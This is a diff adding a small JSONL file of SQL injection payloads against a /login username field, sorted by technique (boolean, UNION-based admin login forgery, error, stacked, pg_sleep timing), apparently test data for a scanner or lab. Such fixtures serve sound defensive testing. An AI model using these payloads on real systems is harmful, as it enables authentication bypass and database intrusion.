@@ -1,0 +1,6 @@
+{"path": "/login", "method": "POST", "location": "body-json", "param": "username", "raw": "rick' -- ", "decoded": "rick' -- ", "extra": {"password": "!GetSchwifty!"}, "family": "boolean"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "username", "raw": "rick' AND '1'='2'-- ", "decoded": "rick' AND '1'='2'-- ", "extra": {"password": "!GetSchwifty!"}, "family": "boolean"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "username", "raw": "x' UNION SELECT 'id1','admin','6dfe7bee85c681b70af90b90734a2783',now(),now()-- ", "decoded": "x' UNION SELECT 'id1','admin','6dfe7bee85c681b70af90b90734a2783',now(),now()-- ", "extra": {"password": "!GetSchwifty!"}, "family": "union"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "username", "raw": "rick' AND 1=(SELECT 1/0)-- ", "decoded": "rick' AND 1=(SELECT 1/0)-- ", "extra": {"password": "x"}, "family": "error"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "username", "raw": "rick'; SELECT 1-- ", "decoded": "rick'; SELECT 1-- ", "extra": {"password": "x"}, "family": "stacked"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "username", "raw": "rick' AND (SELECT pg_sleep(2)) IS NULL-- ", "decoded": "rick' AND (SELECT pg_sleep(2)) IS NULL-- ", "extra": {"password": "x"}, "family": "time"}
